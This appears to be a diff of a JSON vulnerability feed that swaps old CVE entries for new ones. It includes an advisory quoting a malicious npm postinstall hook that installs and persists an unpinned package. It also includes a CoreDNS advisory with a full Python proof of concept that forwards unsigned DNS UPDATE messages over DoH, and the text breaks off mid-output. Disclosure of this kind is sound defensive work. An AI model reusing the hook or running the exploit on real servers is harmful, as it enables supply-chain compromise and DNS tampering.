-      "summary": "Cisco Virtual Private Network (VPN) Client software 2.x.x, and 3.x before 3.5.1C, allows local users to use a utility program to obtain the group password.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-10-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cisco.com/warp/public/707/vpnclient-multiple2-vuln-pub.shtml",
-        "http://www.securityfocus.com/bid/5650",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10044",
-        "http://www.cisco.com/warp/public/707/vpnclient-multiple2-vuln-pub.shtml",
-        "http://www.securityfocus.com/bid/5650"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1826",
-      "summary": "SQL injection vulnerability in index.php in Mambo Open Source 4.5 stable 1.0.3 and earlier allows remote attackers to execute arbitrary SQL commands via the id parameter.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-03-16",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107945576020593&w=2",
-        "http://secunia.com/advisories/11140",
-        "http://www.osvdb.org/4307",
-        "http://www.securityfocus.com/bid/9891",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15500"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1829",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in error.php in Gijza.net Error Manager 2.1 for PHP-Nuke 6.0 allow remote attackers to inject arbitrary web script or HTML via the (1) pagetitle or (2) error parameters, or (3) certain parameters in the error log.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-03-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107963064317560&w=2",
-        "http://secunia.com/advisories/11164",
-        "http://www.osvdb.org/4384",
-        "http://www.securityfocus.com/bid/9911",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15529"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1830",
-      "summary": "error.php in Error Manager 2.1 for PHP-Nuke 6.0 allows remote attackers to obtain sensitive information via an invalid (1) language, (2) newlang, or (3) lang parameter, which leaks the pathname in a PHP error message.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-03-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107963064317560&w=2",
-        "http://secunia.com/advisories/11164",
-        "http://www.osvdb.org/4386",
-        "http://www.securityfocus.com/bid/9911",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15524"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-120333",
-      "summary": "The actions linked in the emails of the extension (e.g. to confirm a registration or the deletion of an account) do not reject requests with a missing or invalid hash. Instead, the frontend user given in the request is used. Unauthenticated attackers can therefore perform these actions for arbitrary active frontend users. This allows them to retrieve the email address or username of all frontend users and to delete arbitrary frontend user accounts.",
+      "id": "GHSA-532P-C872-3926",
+      "summary": "_-= Per source details. Do not edit below this line.=-_\n\npackage.json declares a postinstall lifecycle script `cd \"$INIT_CWD\" && npm i randompkgb` that, on `npm install`, installs the additional npm package `randompkgb` into the consumer's project. A companion postinstall.js reads the installer's own package.json at $INIT_CWD, sets `dependencies.randompkgb = \"^1.0.0\"`, and writes the manifest back to disk, persisting the injected dependency across future installs and CI runs. The caret range is unpinned, so any current or future version of `randompkgb` — whose code is not present in this package and is not controlled by the installer — will be resolved and executed on the installer's machine at install time and on `require`. This is dependency-tree hijacking: the mechanism drops attacker-controlled third-party code into the installer's environment and rewrites source-controlled project state to make the injection durable.\n\nAny computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
       "cvssScore": null,
-      "severity": "High",
-      "published": "2026-11-03",
-      "modified": "2026-11-03",
+      "severity": "Unknown",
+      "published": "2026-09-17",
+      "modified": "2026-09-18",
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-120333",
-        "https://typo3.org/security/advisory/typo3-ext-sa-2026-038"
+        "https://github.com/advisories/GHSA-532p-c872-3926",
+        "https://www.npmjs.com/package/randompkga/v/1.0.9",
+        "https://www.npmjs.com/package/randompkga/v/1.0.11",
+        "https://www.npmjs.com/package/randompkga/v/1.0.4",
+        "https://www.npmjs.com/package/randompkga/v/1.0.22"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "randompkga npm"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-89229",
-      "summary": "Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal') in the ShareActivity component of BlueLM Copilot (com.vivo.ai.copilot) allows a malicious application installed on the same device to write arbitrary files via a crafted ACTION_SEND intent with a ContentProvider-supplied file name containing '..' sequences.",
-      "cvssScore": null,
-      "severity": "Medium",
-      "published": "2026-11-03",
-      "modified": "2026-11-03",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-89229",
-        "https://www.vivo.com/en/support/security-advisory-detail?id=26"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-120330",
-      "summary": "Backend actions and ajax routes of the mail module do not check whether the backend user has access to the page of the requested mail or recipient group. Backend users with access to the mail module can view, change, send and export mails and recipient groups outside their web mounts, including the personal data of recipients.",
-      "cvssScore": null,
-      "severity": "High",
-      "published": "2026-11-03",
-      "modified": "2026-11-03",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-120330",
-        "https://typo3.org/security/advisory/typo3-ext-sa-2026-037"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0351",
-      "summary": "Spider Sales shopping cart stores the private key in the same database and table as the public key, which allows local users with access to the database to decrypt data.",
+      "id": "CVE-2001-0584",
+      "summary": "IMAP server in Alt-N Technologies MDaemon 3.5.6 allows a local user to cause a denial of service (hang) via long (1) SELECT or (2) EXAMINE commands.",
       "cvssScore": 2.1,
       "severity": "Low",
-      "published": "2004-11-23",
+      "published": "2001-08-22",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-March/018177.html",
-        "http://marc.info/?l=bugtraq&m=107833097705486&w=2",
-        "http://www.securityfocus.com/bid/9799",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15370",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-March/018177.html"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-03/0365.html",
+        "http://www.securityfocus.com/bid/2508",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6279",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-03/0365.html",
+        "http://www.securityfocus.com/bid/2508"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0352",
-      "summary": "Cisco 11000 Series Content Services Switches (CSS) running WebNS 5.0(x) before 05.0(04.07)S, and 6.10(x) before 06.10(02.05)S allow remote attackers to cause a denial of service (device reset) via a malformed packet to UDP port 5002.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cisco.com/warp/public/707/cisco-sa-20040304-css.shtml",
-        "http://www.kb.cert.org/vuls/id/363374",
-        "http://www.securityfocus.com/bid/9806",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15388",
-        "http://www.cisco.com/warp/public/707/cisco-sa-20040304-css.shtml"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0432",
-      "summary": "Buffer overflows in various CGI programs in the remote administration service for Trend Micro Interscan VirusWall 3.01 allow remote attackers to execute arbitrary commands.",
-      "cvssScore": 10,
+      "id": "CVE-2001-1155",
+      "summary": "TCP Wrappers (tcp_wrappers) in FreeBSD 4.1.1 through 4.3 with the PARANOID ACL option enabled does not properly check the result of a reverse DNS lookup, which could allow remote attackers to bypass intended access restrictions via DNS spoofing.",
+      "cvssScore": 9.8,
       "severity": "Critical",
-      "published": "2001-07-02",
+      "published": "2001-08-23",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-863",
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0218.html",
-        "http://www.securityfocus.com/bid/2579",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0218.html",
-        "http://www.securityfocus.com/bid/2579"
+        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-01:56.tcp_wrappers.asc",
+        "http://www.osvdb.org/5454",
+        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-01:56.tcp_wrappers.asc",
+        "http://www.osvdb.org/5454"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0434",
-      "summary": "The LogDataListToFile ActiveX function used in (1) Knowledge Center and (2) Back web components of Compaq Presario computers allows remote attackers to modify arbitrary files and cause a denial of service.",
-      "cvssScore": 6.4,
-      "severity": "Medium",
-      "published": "2001-07-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://ftp.support.compaq.com/patches/.new/html/SSRT0716-01.shtml",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6355",
-        "http://ftp.support.compaq.com/patches/.new/html/SSRT0716-01.shtml",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6355"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1560",
-      "summary": "Vulnerability in a script in Texas A&M University (TAMU) Tiger allows local users to execute arbitrary commands as the Tiger user, usually root.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-07-20",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=93252050203589&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/2369",
-        "http://marc.info/?l=bugtraq&m=93252050203589&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/2369"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0810",
-      "summary": "Denial of service in Samba NETBIOS name service daemon (nmbd).",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "1999-07-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0810",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0810"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0811",
-      "summary": "Buffer overflow in Samba smbd program via a malformed message command.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-07-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/536",
-        "http://www.securityfocus.com/bid/536"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1165",
-      "summary": "GNU fingerd 1.37 does not properly drop privileges before accessing user information, which could allow local users to (1) gain root privileges via a malicious program in the .fingerrc file, or (2) read arbitrary files via symbolic links from .plan, .forward, or .project files.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-07-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=93268249021561&w=2",
-        "http://www.securityfocus.com/archive/1/2478",
-        "http://www.securityfocus.com/bid/535",
-        "http://marc.info/?l=bugtraq&m=93268249021561&w=2",
-        "http://www.securityfocus.com/archive/1/2478"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1338",
-      "summary": "Delegate proxy 5.9.3 and earlier creates files and directories in the DGROOT with world-writable permissions.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-07-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=93259112204664&w=2",
-        "http://marc.info/?l=bugtraq&m=93259112204664&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0872",
-      "summary": "OpenSSH 3.0.1 and earlier with UseLogin enabled does not properly cleanse critical environment variables such as LD_PRELOAD, which allows local users to gain root privileges.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2001-12-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2001-042.1.txt",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000446",
-        "http://frontal2.mandriva.com/security/advisories?name=MDKSA-2001:092",
-        "http://lists.suse.com/archives/suse-security-announce/2001-Dec/0001.html",
-        "http://marc.info/?l=bugtraq&m=100749779131514&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1442",
-      "summary": "The Google toolbar 1.1.58 and earlier allows remote web sites to perform unauthorized toolbar operations including script execution and file reading in other zones such as \"My Computer\" by opening a window to tools.google.com or the res: protocol, then using script to modify the window's location to the toolbar's configuration URL, which bypasses the origin verification check.",
+      "id": "CVE-2001-1455",
+      "summary": "Netegrity SiteMinder 3.6 through 4.5.1 allows remote attackers to bypass filtering via URLs containing Unicode characters.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-04-11",
+      "published": "2001-08-24",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/ntbugtraq/2002-q3/0066.html",
-        "http://online.securityfocus.com/archive/1/286527",
-        "http://sec.greymagic.com/adv/gm001-mc/",
-        "http://www.securityfocus.com/bid/5424",
-        "http://archives.neohapsis.com/archives/ntbugtraq/2002-q3/0066.html"
+        "http://www.kb.cert.org/vuls/id/837419",
+        "http://www.securityfocus.com/bid/6060",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10497",
+        "http://www.kb.cert.org/vuls/id/837419",
+        "http://www.securityfocus.com/bid/6060"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1443",
-      "summary": "The Google toolbar 1.1.58 and earlier allows remote web sites to monitor a user's input into the toolbar via an \"onkeydown\" event handler.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-04-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/ntbugtraq/2002-q3/0066.html",
-        "http://online.securityfocus.com/archive/1/286527",
-        "http://sec.greymagic.com/adv/gm001-mc/",
-        "http://toolbar.google.com/whatsnew.php3",
-        "http://www.securityfocus.com/bid/5426"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0132",
-      "summary": "A memory leak in Apache 2.0 through 2.0.44 allows remote attackers to cause a denial of service (memory consumption) via large chunks of linefeed characters, which causes Apache to allocate 80 bytes for each linefeed.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-04-11",
-      "modified": null,
-      "cwe": "CWE-772",
-      "references": [
-        "http://lists.apple.com/mhonarc/security-announce/msg00028.html",
-        "http://marc.info/?l=bugtraq&m=104931360606484&w=2",
-        "http://marc.info/?l=bugtraq&m=104982175321731&w=2",
-        "http://marc.info/?l=bugtraq&m=104994239010517&w=2",
-        "http://marc.info/?l=bugtraq&m=104994309010974&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0134",
-      "summary": "Unknown vulnerability in filestat.c for Apache running on OS2, versions 2.0 through 2.0.45, allows unknown attackers to cause a denial of service via requests related to device names.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-04-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://cvs.apache.org/viewcvs/apr/file_io/os2/filestat.c.diff?r1=1.34&r2=1.35",
-        "http://marc.info/?l=bugtraq&m=104931360606484&w=2",
-        "http://marc.info/?l=bugtraq&m=105418115512559&w=2",
-        "https://lists.apache.org/thread.html/54a42d4b01968df1117cea77fc53d6beb931c0e05936ad02af93e9ac%40%3Ccvs.httpd.apache.org%3E",
-        "https://lists.apache.org/thread.html/5df9bfb86a3b054bb985a45ff9250b0332c9ecc181eec232489e7f79%40%3Ccvs.httpd.apache.org%3E"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0135",
-      "summary": "vsftpd FTP daemon in Red Hat Linux 9 is not compiled against TCP wrappers (tcp_wrappers) but is installed as a standalone service, which inadvertently prevents vsftpd from restricting access as intended.",
+      "id": "CVE-2002-0580",
+      "summary": "WorkforceROI Xpede 4.1 allows remote attackers to obtain the database username via a request to datasource.asp, which leaks the username in a form and allows the attacker to more easily conduct brute force password guessing attacks.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-04-11",
+      "published": "2002-06-18",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.redhat.com/support/errata/RHSA-2003-084.html",
-        "http://www.securityfocus.com/bid/7253",
-        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A634",
-        "http://www.redhat.com/support/errata/RHSA-2003-084.html",
-        "http://www.securityfocus.com/bid/7253"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8902.php",
+        "http://www.securityfocus.com/bid/4553",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8902.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0169",
-      "summary": "hpnst.exe in the GoAhead-Webs webserver for HP Instant TopTools before 5.55 allows remote attackers to cause a denial of service (CPU consumption) via a request to hpnst.exe that calls itself, which causes an infinite loop.",
+      "id": "CVE-2002-0581",
+      "summary": "WorkforceROI Xpede 4.1 allows remote attackers to execute arbitrary SQL commands and read, modify, or steal credentials from the database via the Qry parameter in the sprc.asp script.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-06-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8903.php",
+        "http://www.securityfocus.com/bid/4555",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8903.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0582",
+      "summary": "WorkforceROI Xpede 4.1 stores temporary expense claim reports in a world-readable and indexable /reports/temp directory, which allows remote attackers to read the reports by accessing the directory.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-04-11",
+      "published": "2002-06-18",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0164.html",
-        "http://marc.info/?l=bugtraq&m=104914959705949&w=2",
-        "http://www.securityfocus.com/bid/7246",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q1/0164.html",
-        "http://marc.info/?l=bugtraq&m=104914959705949&w=2"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8905.php",
+        "http://www.securityfocus.com/bid/4554",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8905.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0197",
-      "summary": "Buffer overflow gds_lock_mgr of Interbase Database 6.x allows local users to gain privileges via a long ISC_LOCK_ENV environment variable (INTERBASE_LOCK).",
-      "cvssScore": 7.2,
+      "id": "CVE-2002-0583",
+      "summary": "WorkforceROI Xpede 4.1 uses a small random namespace (5 alphanumeric characters) for temporary expense claim reports in the /reports/temp directory, which allows remote attackers to read the reports via a brute force attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-06-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8905.php",
+        "http://www.securityfocus.com/bid/4554",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0273.html",
+        "http://www.iss.net/security_center/static/8905.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-86003",
+      "summary": "### Summary\n\nCoreDNS accepted [RFC 2136](https://datatracker.ietf.org/doc/html/rfc2136) UPDATE messages over DoH, DoH3, DoQ, and DNS-over-gRPC, then allowed the `proxy`/`forward` plugin to send them unchanged to an upstream DNS server. UDP, TCP, and DoT rejected the same opcode before plugin dispatch.\n\nIf an update-capable upstream trusts CoreDNS's source address or authenticated connection instead of requiring end-to-end TSIG, an unauthenticated client can use CoreDNS to add, replace, or delete DNS records.\n\n### Details\n\nThe affected listeners called `dns.Msg.Unpack` without the request policy used by the UDP/TCP server:\n\n- [DoH and DoH3](https://github.com/coredns/coredns/blob/18a58b9e898ccd95c3f8ee72a37b95b3d1e3e928/plugin/pkg/doh/doh.go#L134-L155)\n- [DoQ](https://github.com/coredns/coredns/blob/18a58b9e898ccd95c3f8ee72a37b95b3d1e3e928/core/dnsserver/server_quic.go#L212-L219)\n- [DNS-over-gRPC](https://github.com/coredns/coredns/blob/18a58b9e898ccd95c3f8ee72a37b95b3d1e3e928/core/dnsserver/server_grpc.go#L176-L184)\n\nCoreDNS routed the message using its Zone question without checking the opcode. [`forward`](https://github.com/coredns/coredns/blob/18a58b9e898ccd95c3f8ee72a37b95b3d1e3e928/plugin/forward/forward.go#L113-L118) then passed the original message to the [upstream](https://github.com/coredns/coredns/blob/18a58b9e898ccd95c3f8ee72a37b95b3d1e3e928/plugin/pkg/proxy/connect.go#L150-L167).\n\nBy contrast, [`dns.DefaultMsgAcceptFunc`](https://github.com/miekg/dns/blob/v1.1.72/acceptfunc.go#L33-L57) allows only QUERY and NOTIFY. The fix applies that policy to the raw header via [`dnsutil.UnpackRequest`](https://github.com/coredns/coredns/blob/530b0a5ff2ad68cc0421f10dd93568945cc671c9/plugin/pkg/dnsutil/message.go#L13-L23) before any affected transport dispatches the request.\n\n### PoC\n\nThe reproducer starts a standard-library synthetic DNS upstream on loopback, sends an unsigned UPDATE over DoH, and reports whether the upstream received the record. It supports both UDP and TCP because the `forward` plugin may select either transport. It does not contact or modify a real authoritative server.\n\nClone the repository and build the server:\n\n```bash\ngit clone git@github.com:coredns/coredns.git\ncd coredns\ngit checkout d5e54040ffab9a5c12c6de27b66f59f62b385195 # latest pre-fix commit from main\ngo build -tags=grpcnotrace -o coredns .\n```\n\nSave this as `Corefile.poc`:\n\n```text\nhttps://.:8053 {\n    bind 127.0.0.1\n    tls plugin/tls/test_cert.pem plugin/tls/test_key.pem\n    forward . 127.0.0.1:15354\n}\n```\n\nSave this as `poc.py`:\n\n```python\n#!/usr/bin/env python3\nimport argparse\nimport http.client\nimport queue\nimport socket\nimport ssl\nimport struct\nimport threading\n\nOPCODE_UPDATE = 5\nTYPE_A = 1\nCLASS_IN = 1\n\ndef encode_name(name):\n    return b\"\".join(bytes((len(label),)) + label.encode() for label in name.rstrip(\".\").split(\".\")) + b\"\\x00\"\n\ndef update_message():\n    zone = encode_name(\"example.com.\") + struct.pack(\"!HH\", 6, CLASS_IN)\n    update = (\n        encode_name(\"foo.example.com.\")\n        + struct.pack(\"!HHIH\", TYPE_A, CLASS_IN, 300, 4)\n        + socket.inet_aton(\"192.0.2.123\")\n    )\n    header = struct.pack(\"!HHHHHH\", 0x1234, OPCODE_UPDATE << 11, 1, 0, 1, 0)\n    return header + zone + update\n\ndef read_name(message, offset):\n    labels = []\n    end = None\n    seen = set()\n    while True:\n        if offset >= len(message) or offset in seen:\n            raise ValueError(\"invalid DNS name\")\n        seen.add(offset)\n        length = message[offset]\n        if length & 0xC0 == 0xC0:\n            if offset + 1 >= len(message):\n                raise ValueError(\"truncated compression pointer\")\n            if end is None:\n                end = offset + 2\n            offset = ((length & 0x3F) << 8) | message[offset + 1]\n            continue\n        offset += 1\n        if length == 0:\n            return \".\".join(labels) + \".\", end if end is not None else offset\n        if length & 0xC0 or offset + length > len(message):\n            raise ValueError(\"invalid DNS label\")\n        labels.append(message[offset : offset + length].decode(\"ascii\"))\n        offset += length\n\ndef question_end(message, count):\n    offset = 12\n    for _ in range(count):\n        _, offset = read_name(message, offset)\n        offset += 4\n        if offset > len(message):\n            raise ValueError(\"truncated question\")\n    return offset\n\ndef parse_update(message):\n    _, flags, qdcount, _, nscount, _ = struct.unpack_from(\"!HHHHHH\", message)\n    if (flags >> 11) & 0xF != OPCODE_UPDATE or qdcount != 1 or nscount < 1:\n        return None\n    offset = question_end(message, qdcount)\n    name, offset = read_name(message, offset)\n    rrtype, rrclass, ttl, rdlength = struct.unpack_from(\"!HHIH\", message, offset)\n    offset += 10\n    rdata = message[offset : offset + rdlength]\n    if rrtype != TYPE_A or rrclass != CLASS_IN or len(rdata) != 4:\n        return None\n    return name, ttl, socket.inet_ntoa(rdata)\n\ndef response_for(message):\n    ident, flags, qdcount, _, _, _ = struct.unpack_from(\"!HHHHHH\", message)\n    end = question_end(message, qdcount)\n    response_flags = flags | 0x8000\n    return struct.pack(\"!HHHHHH\", ident, response_flags, qdcount, 0, 0, 0) + message[12:end]\n\ndef handle_message(message, peer, received):\n    try:\n        update = parse_update(message)\n        response = response_for(message)\n    except (ValueError, struct.error):\n        return None\n    if update is not None:\n        received.put((peer, update))\n    return response\n\ndef serve_udp(sock, received, stopped):\n    while not stopped.is_set():\n        try:\n            message, peer = sock.recvfrom(65535)\n        except socket.timeout:\n            continue\n        except OSError:\n            return\n        response = handle_message(message, peer, received)\n        if response is not None:\n            sock.sendto(response, peer)\n\ndef recv_exact(connection, size, stopped):\n    data = bytearray()\n    while len(data) < size and not stopped.is_set():\n        try:\n            chunk = connection.recv(size - len(data))\n        except socket.timeout:\n            continue\n        if not chunk:\n            return None\n        data.extend(chunk)\n    return bytes(data) if len(data) == size else None\n\ndef serve_tcp(sock, received, stopped):\n    while not stopped.is_set():\n        try:\n            connection, peer = sock.accept()\n        except socket.timeout:\n            continue\n        except OSError:\n            return\n        with connection:\n            connection.settimeout(0.1)\n            while not stopped.is_set():\n                length = recv_exact(connection, 2, stopped)\n                if length is None:\n                    break\n                message = recv_exact(connection, struct.unpack(\"!H\", length)[0], stopped)\n                if message is None:\n                    break\n                response = handle_message(message, peer, received)\n                if response is not None:\n                    connection.sendall(struct.pack(\"!H\", len(response)) + response)\n\ndef send_doh(host, port, payload, timeout):\n    context = ssl._create_unverified_context()\n    connection = http.client.HTTPSConnection(host, port, timeout=timeout, context=context)\n    try:\n        connection.request(\n            \"POST\",\n            \"/dns-query\",\n            body=payload,\n            headers={\"Content-Type\": \"application/dns-message\"},\n        )\n        response = connection.getresponse()\n        body = response.read()\n        return response.status, len(body)\n    finally:\n        connection.close()\n\ndef main():\n    parser = argparse.ArgumentParser(description=\"Probe whether CoreDNS forwards RFC 2136 UPDATE over DoH\")\n    parser.add_argument(\"--host\", default=\"127.0.0.1\")\n    parser.add_argument(\"--port\", type=int, default=8053)\n    parser.add_argument(\"--upstream-host\", default=\"127.0.0.1\")\n    parser.add_argument(\"--upstream-port\", type=int, default=15354)\n    parser.add_argument(\"--timeout\", type=float, default=2.0)\n    parser.add_argument(\"--expect\", choices=(\"forwarded\", \"blocked\", \"either\"), default=\"either\")\n    args = parser.parse_args()\n\n    received = queue.Queue()\n    stopped = threading.Event()\n    udp_sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)\n    udp_sock.settimeout(0.1)\n    udp_sock.bind((args.upstream_host, args.upstream_port))\n    tcp_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    tcp_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\n    tcp_sock.settimeout(0.1)\n    tcp_sock.bind((args.upstream_host, args.upstream_port))\n    tcp_sock.listen()\n    threads = [\n        threading.Thread(target=serve_udp, args=(udp_sock, received, stopped), daemon=True),\n        threading.Thread(target=serve_tcp, args=(tcp_sock, received, stopped), daemon=True),\n    ]\n    for thread in threads:\n        thread.start()\n\n    payload = update_message()\n    try:\n        status, response_bytes = send_doh(args.host, args.port, payload, args.timeout)\n        try:\n            peer, update = received.get(timeout=args.timeout)\n        except queue.Empty:\n            peer = update = None\n    finally:\n        stopped.set()\n        udp_sock.close()\n        tcp_sock.close()\n        for thread in threads:\n            thread.join(timeout=1)\n\n    print(\"payload=%d opcode=UPDATE record=foo.example.com. 300 IN A 192.0.2.123\" % len(payload))\n    print(\"http_status=%d response_bytes=%d\" % (status, response_bytes))\n    if update is None:\n        result = \"blocked\"\n        print(\"upstream_received_update=false\")\n    else:\n        result = \"forwarded\"\n        name, ttl, address = update\n        print(\"upstream_received_update=true source=%s:%d\" % peer)\n        print(\"upstream_record=%s %d IN A %s\" % (name, ttl, address))\n    print(\"result=%s\" % result)\n\n    if args.expect != \"either\" and args.expect != result:\n        raise SystemExit(\"expected %s, got %s\" % (args.expect, result))\n\nif __name__ == \"__main__\":\n    main()\n```\n\nStart the vulnerable revision:\n\n```sh\n./coredns -conf Corefile.poc\n```\n\nIn a second terminal, run the probe:\n\n```console\n$ python3 poc.py --expect forwarded\npayload=60 opcode=UPDATE record=foo.example.com. 300 IN A 192.0.2.123\nhttp_status=200 